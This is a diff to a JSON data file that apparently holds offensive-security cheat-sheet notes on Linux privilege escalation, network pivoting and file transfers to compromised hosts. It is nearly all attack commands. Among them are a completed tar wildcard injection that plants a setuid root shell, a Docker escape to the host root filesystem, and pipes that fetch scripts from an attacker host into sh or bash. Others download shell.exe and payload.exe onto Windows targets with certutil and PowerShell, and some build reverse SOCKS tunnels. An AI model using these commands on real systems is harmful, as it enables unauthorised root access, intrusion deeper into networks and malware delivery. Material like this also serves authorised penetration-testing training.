@@ -179,7 +179,7 @@
         "12. Interactive TTY Stabilization & Terminal Spawning"
       ],
       "backlinks": [],
-      "rawMarkdown": "# 04. Linux Privilege Escalation Master Guide\n\n> [!NOTE]\n> Privilege escalation on Linux relies on identifying misconfigured permissions, SUID binaries, custom root cronjobs, or kernel vulnerabilities.\n\n## 1. SUID Binaries & Capabilities\nFind all files with SUID bit set:\n```bash\nfind / -perm -4000 -type f -exec ls -la {} 2>/dev/null \\;\n```\nAudit binary capabilities:\n```bash\ngetcap -r / 2>/dev/null\n```\n\n## 2. Sudo Privileges & GTFOBins\nCheck current user permissions:\n```bash\nsudo -l\n```\n\n## 3. Automated Enumeration\nPipe LinPEAS directly into bash memory:\n```bash\ncurl -L http://{LHOST}:8000/linpeas.sh | sh\n```\nSniff transient cronjobs with pspy without root privileges:\n```bash\n./pspy64 -pf -i 1000\n```\n\n## 4. Tar Wildcard Injection Exploit\nIf a root cronjob runs `tar -czf backup.tar.gz *`:\n```bash\ntouch /var/backup/--checkpoint=1\ntouch \"/var/backup/--checkpoint-action=exec=sh root.sh\"\n```\n\n## 5. Docker Container Escape\nMount the host root filesystem from inside Docker:\n```bash\ndocker run -v /:/host -it alpine chroot /host /bin/bash\n```\n\n> [!TIP]\n> Check extracted hashes against [[10. Password Cracking & Hash Identification]].\n"
+      "rawMarkdown": "# 04. Linux Privilege Escalation Master Guide\n\n> [!NOTE]\n> Privilege escalation on Linux relies on identifying misconfigured permissions, SUID binaries, custom root cronjobs, or kernel vulnerabilities.\n\n## 1. SUID Binaries & Capabilities\nFind all files with SUID bit set:\n```bash\nfind / -perm -4000 -type f -exec ls -la {} 2>/dev/null \\;\n```\nAudit binary capabilities:\n```bash\ngetcap -r / 2>/dev/null\n```\n\n## 2. Sudo Privileges & GTFOBins\nCheck current user permissions:\n```bash\nsudo -l\n```\n\n## 3. Automated Enumeration\nPipe LinPEAS directly into bash memory:\n```bash\ncurl -L http://{LHOST}:8000/linpeas.sh | sh\n```\nSniff transient cronjobs with pspy without root privileges:\n```bash\n./pspy64 -pf -i 1000\n```\n\n## 4. Tar Wildcard Injection Exploit\nIf a root cronjob runs `tar -czf backup.tar.gz *`:\n```bash\necho 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' > /var/backup/root.sh\ntouch /var/backup/--checkpoint=1\ntouch \"/var/backup/--checkpoint-action=exec=sh root.sh\"\n# after the job runs:\n/tmp/rb -p\n```\n\n## 5. Docker Container Escape\nMount the host root filesystem from inside Docker:\n```bash\ndocker run -v /:/host -it alpine chroot /host /bin/bash\n```\n\n> [!TIP]\n> Check extracted hashes against [[10. Password Cracking & Hash Identification]].\n"
     },
     {
       "id": "05-windows-privesc-lolbas",
@@ -375,12 +375,12 @@
       "enSummary": "Network pivoting: Chisel SOCKS5 reverse proxies, SSH port forwarding, and Proxychains routing.",
       "metaSummary": "Deep network pivoting: Ligolo-ng TUN routing, Chisel SOCKS5 reverse proxies, SSH port forwarding, and Proxychains routing.",
       "commands": [
-        "./chisel server -p 8000 --reverse",
-        "./chisel client {LHOST}:8000 R:socks",
+        "./chisel server -p 8001 --reverse",
+        "./chisel client {LHOST}:8001 R:socks",
         "ssh -D 1080 -f -C -q -N {USER}@{TARGET_IP}",
         "ssh -L 9999:127.0.0.1:8443 {USER}@{TARGET_IP} -N",
-        "ssh -R {LPORT}:127.0.0.1:80 {USER}@{LHOST} -N",
-        "proxychains4 -q nmap -sT -Pn -p 21,22,80,445,3389 172.16.1.10",
+        "ssh -N -R 9999:127.0.0.1:80 kali@{LHOST}",
+        "proxychains4 -q nmap -sT -Pn -n --top-ports 100 {TARGET_IP}",
         "socat TCP-LISTEN:8080,fork,reuseaddr TCP:{LHOST}:{LPORT}",
         "netsh interface portproxy add v4tov4 listenport=8080 listenaddress=0.0.0.0 connectport=80 connectaddress=192.168.1.50"
       ],
@@ -391,7 +391,7 @@
         "11. Offensive File Transfers Across Restricted Networks"
       ],
       "backlinks": [],
-      "rawMarkdown": "# 09. Pivoting, Tunnels & Lateral Movement\n\n> [!NOTE]\n> In multi-tiered networks, compromised dual-homed hosts act as pivot jumpboxes into isolated internal subnets. This note covers Chisel tunnelling, SSH port forwarding, and Proxychains routing; TUN-based routing tools and general lateral movement are not covered.\n\n## 1. Chisel Reverse SOCKS Tunnel\n- **Attacker Server**:\n  ```bash\n  ./chisel server -p 8000 --reverse\n  ```\n- **Victim Client**:\n  ```bash\n  ./chisel client {LHOST}:8000 R:socks\n  ```\n\n## 2. SSH Port Forwarding\n- **Dynamic SOCKS5 Proxy (-D)**:\n  ```bash\n  ssh -D 1080 -f -C -q -N {USER}@{TARGET_IP}\n  ```\n- **Local Port Forward (-L)**:\n  ```bash\n  ssh -L 9999:127.0.0.1:8443 {USER}@{TARGET_IP} -N\n  ```\n- **Remote Port Forward (-R)**:\n  ```bash\n  ssh -R {LPORT}:127.0.0.1:80 {USER}@{LHOST} -N\n  ```\n\n## 3. Proxychains Scanning\nRoute tools through configured SOCKS5 proxy:\n```bash\nproxychains4 -q nmap -sT -Pn -p 21,22,80,445,3389 172.16.1.10\n```\n\n> [!TIP]\n> Stage tunnel binaries using [[11. Offensive File Transfers Across Restricted Networks]].\n"
+      "rawMarkdown": "# 09. Pivoting, Tunnels & Lateral Movement\n\n> [!NOTE]\n> In multi-tiered networks, compromised dual-homed hosts act as pivot jumpboxes into isolated internal subnets. This note covers Chisel tunnelling, SSH port forwarding, and Proxychains routing; TUN-based routing tools and general lateral movement are not covered.\n\n## 1. Chisel Reverse SOCKS Tunnel\n- **Attacker Server** (port 8001 keeps it clear of a web server on 8000):\n  ```bash\n  ./chisel server -p 8001 --reverse\n  ```\n- **Victim Client**:\n  ```bash\n  ./chisel client {LHOST}:8001 R:socks\n  ```\n\n## 2. SSH Port Forwarding\n- **Dynamic SOCKS5 Proxy (-D)**:\n  ```bash\n  ssh -D 1080 -f -C -q -N {USER}@{TARGET_IP}\n  ```\n- **Local Port Forward (-L)**:\n  ```bash\n  ssh -L 9999:127.0.0.1:8443 {USER}@{TARGET_IP} -N\n  ```\n- **Remote Port Forward (-R)**, run on the target to publish its port 80 on your machine at 127.0.0.1:9999 (needs an SSH server on your side):\n  ```bash\n  ssh -N -R 9999:127.0.0.1:80 kali@{LHOST}\n  ```\n\n## 3. Proxychains Scanning\nAdd `socks5 127.0.0.1 1080` as the last line of /etc/proxychains4.conf, set Target IP to the internal host, then run tools through it (TCP connect scans only):\n```bash\nproxychains4 -q nmap -sT -Pn -n --top-ports 100 {TARGET_IP}\n```\n\n> [!TIP]\n> Stage tunnel binaries using [[11. Offensive File Transfers Across Restricted Networks]].\n"
     },
     {
       "id": "10-password-cracking-hashcat",
@@ -467,11 +467,11 @@
       "commands": [
         "python3 -m http.server 8000",
         "powershell -c \"Invoke-WebRequest -Uri http://{LHOST}:8000/shell.exe -OutFile C:\\Windows\\Temp\\shell.exe\"",
-        "certutil -urlcache -split -f http://{LHOST}:8000/payload.exe C:\\Temp\\payload.exe",
-        "sudo impacket-smbserver share $(pwd) -smb2support",
-        "net use Z: \\\\{LHOST}\\share /user:guest \"\" && copy Z:\\tool.exe C:\\Temp\\tool.exe",
+        "certutil -urlcache -split -f http://{LHOST}:8000/payload.exe C:\\Windows\\Temp\\payload.exe",
+        "sudo impacket-smbserver share $(pwd) -smb2support -username zb -password zb",
+        "net use Z: \\\\{LHOST}\\share /user:guest \"\" && copy Z:\\tool.exe C:\\Windows\\Temp\\tool.exe",
         "cat file.bin | base64 -w 0",
-        "[IO.File]::WriteAllBytes(\"C:\\Temp\\tool.exe\", [Convert]::FromBase64String(\"BASE64_STRING\"))",
+        "[IO.File]::WriteAllBytes(\"C:\\Windows\\Temp\\tool.exe\", [Convert]::FromBase64String(\"BASE64_STRING\"))",
         "curl -sSL http://{LHOST}:8000/script.sh | bash"
       ],
       "relPath": "08 File Transfers & Exfiltration/08.1 File Ingestion/11. Offensive File Transfers Across Restricted Networks.md",
@@ -481,7 +481,7 @@
         "04. Linux Privilege Escalation Master Guide"
       ],
       "backlinks": [],
-      "rawMarkdown": "# 11. Offensive File Transfers Across Restricted Networks\n\n> [!NOTE]\n> Dropping binaries on target hosts requires reliable transfer methods when direct downloads are blocked. This note covers hosting files, Windows downloads, and Base64 encoding transfer; Linux downloads are not covered.\n\n## 1. Hosting Files on Attacker\n```bash\npython3 -m http.server 8000\nsudo impacket-smbserver share $(pwd) -smb2support\n```\n\n## 2. Windows Downloads\n- **PowerShell WebClient**:\n  ```powershell\n  powershell -c \"Invoke-WebRequest -Uri http://{LHOST}:8000/shell.exe -OutFile C:\\Windows\\Temp\\shell.exe\"\n  ```\n- **Certutil (Built-in LOLBAS)**:\n  ```cmd\n  certutil -urlcache -split -f http://{LHOST}:8000/payload.exe C:\\Temp\\payload.exe\n  ```\n\n## 3. Base64 Pipe (Zero Network Transfers)\n- **Encode on Attacker**:\n  ```bash\n  cat binary.exe | base64 -w 0\n  ```\n- **Decode in PowerShell**:\n  ```powershell\n  [IO.File]::WriteAllBytes(\"C:\\Temp\\tool.exe\", [Convert]::FromBase64String(\"BASE64_STRING\"))\n  ```\n\n> [!TIP]\n> Downloaded tools enable privilege escalation in [[04. Linux Privilege Escalation Master Guide]] and [[05. Windows Local Privilege Escalation & LOLBAS]].\n"
+      "rawMarkdown": "# 11. Offensive File Transfers Across Restricted Networks\n\n> [!NOTE]\n> Dropping binaries on target hosts requires reliable transfer methods when direct downloads are blocked. This note covers hosting files, Windows downloads, and Base64 encoding transfer; Linux downloads are not covered.\n\n## 1. Hosting Files on Attacker\n```bash\npython3 -m http.server 8000\nsudo impacket-smbserver share $(pwd) -smb2support -username zb -password zb\n```\n\n## 2. Windows Downloads\n- **PowerShell WebClient**:\n  ```powershell\n  powershell -c \"Invoke-WebRequest -Uri http://{LHOST}:8000/shell.exe -OutFile C:\\Windows\\Temp\\shell.exe\"\n  ```\n- **Certutil (Built-in LOLBAS)**:\n  ```cmd\n  certutil -urlcache -split -f http://{LHOST}:8000/payload.exe C:\\Windows\\Temp\\payload.exe\n  ```\n\n## 3. Base64 Pipe (Zero Network Transfers)\n- **Encode on Attacker**:\n  ```bash\n  cat binary.exe | base64 -w 0\n  ```\n- **Decode in PowerShell**:\n  ```powershell\n  [IO.File]::WriteAllBytes(\"C:\\Windows\\Temp\\tool.exe\", [Convert]::FromBase64String(\"BASE64_STRING\"))\n  ```\n\n> [!TIP]\n> Downloaded tools enable privilege escalation in [[04. Linux Privilege Escalation Master Guide]] and [[05. Windows Local Privilege Escalation & LOLBAS]].\n"
     },
     {
       "id": "12-tty-stabilization-shells",
